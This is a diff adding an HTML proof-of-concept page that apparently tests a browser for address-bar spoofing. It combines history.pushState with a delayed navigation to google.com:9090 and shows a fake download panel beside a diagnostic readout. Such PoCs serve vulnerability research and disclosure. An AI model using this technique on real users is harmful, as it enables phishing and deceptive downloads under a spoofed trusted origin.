@@ -1,0 +1,76 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Origin Desync Login PoC</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<style>
+body{margin:0;font-family:-apple-system,BlinkMacSystemFont,system-ui;background:#f5f5f7}
+button{margin:6px;font-size:14px;padding:8px 12px}
+#panel{display:none;max-width:520px;margin:40px auto;background:#fff;padding:24px;border-radius:16px;box-shadow:0 20px 60px rgba(0,0,0,.2)}
+h2{text-align:center;margin-bottom:6px}
+.sub{text-align:center;color:#666;margin-bottom:20px}
+.download-button{margin-top:20px;width:100%;padding:12px;font-size:16px;border-radius:10px;border:none;background:#007aff;color:#fff}
+pre{margin-top:12px;background:#111;color:#0f0;padding:10px;font-size:11px;max-height:220px;overflow:auto;white-space:pre-wrap}
+#diag{max-width:520px;margin:20px auto;background:#fff;padding:16px;border-radius:12px;font-size:13px}
+#diag b{font-family:ui-monospace,Menlo,monospace}
+</style>
+</head>
+<body>
+
+<div id="diag">
+  <div>THE ONLY THING THAT MATTERS — compare these to the omnibox:</div>
+  <pre id="state"></pre>
+  <div style="text-align:center">
+    <button id="trigger">1. Start PoC (pushState + hang nav)</button>
+  </div>
+</div>
+
+<div id="panel">
+  <h2>Download File</h2>
+  <div class="sub">Click below to download file.php</div>
+  <button class="download-button" onclick="downloadFile()">Download File (file.php)</button>
+</div>
+
+<script>
+const panel = document.getElementById('panel');
+const stateEl = document.getElementById('state');
+let navFired = false;
+
+function refresh() {
+  stateEl.textContent =
+    'location.href    = ' + location.href + '\n' +
+    'location.origin  = ' + location.origin + '\n' +
+    'document.domain  = ' + document.domain + '\n' +
+    'hang nav fired   = ' + navFired + '\n' +
+    'readyState       = ' + document.readyState + '\n' +
+    'time             = ' + new Date().toISOString();
+}
+setInterval(refresh, 300); refresh();
+
+function downloadFile(){
+  const b = new Blob(["<?php echo 'x'; ?>"], {type:'text/plain'});
+  const u = URL.createObjectURL(b);
+  const a = document.createElement('a');
+  a.href = u; a.download = 'file.php';
+  document.body.appendChild(a); a.click(); a.remove();
+}
+
+document.getElementById('trigger').onclick = () => {
+  history.pushState({}, '', '/trusted');
+  panel.style.display = 'block';
+  // Hanging cross-origin navigation. If Chrome were vulnerable, the omnibox
+  // would switch to google.com while THIS document stays rendered.
+  setTimeout(() => { navFired = true; location.href = 'https://google.com:9090'; }, 600);
+};
+
+// Original PoC fired this on first load too, so it navigated away before any
+// interaction. Only the bfcache-restore case is interesting.
+window.addEventListener('pageshow', (e) => {
+  if (!e.persisted) return;
+  navFired = true;
+  location.href = 'https://google.com:9090';
+});
+</script>
+</body>
+</html>
